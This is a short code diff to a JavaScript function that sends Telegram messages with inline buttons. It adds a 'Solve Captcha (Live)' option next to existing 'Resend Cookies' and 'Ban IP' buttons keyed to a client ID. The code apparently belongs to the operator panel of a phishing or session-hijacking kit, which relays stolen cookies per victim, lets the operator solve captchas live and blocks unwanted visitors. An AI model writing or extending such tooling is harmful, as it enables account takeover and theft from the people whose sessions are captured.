@@ -26,6 +26,13 @@ function sendTelegramMessage(message, clientId = null, buttons = false, options 
       kb.push([{ text: '📨 Resend Cookies', callback_data: `resend_cookies:${clientId}` }]);
       kb.push([{ text: '❌ Ban IP', callback_data: `ban_ip:${clientId}` }]);
       payload.reply_markup = { inline_keyboard: kb };
+    } else if (buttons === 'captcha') {
+      const kb = [];
+      if (options && options.captchaUrl) {
+        kb.push([{ text: '🧩 Solve Captcha (Live)', url: options.captchaUrl }]);
+      }
+      kb.push([{ text: '❌ Ban IP', callback_data: `ban_ip:${clientId}` }]);
+      payload.reply_markup = { inline_keyboard: kb };
     } else if (buttons === 'banOnly') {
       payload.reply_markup = {
         inline_keyboard: [
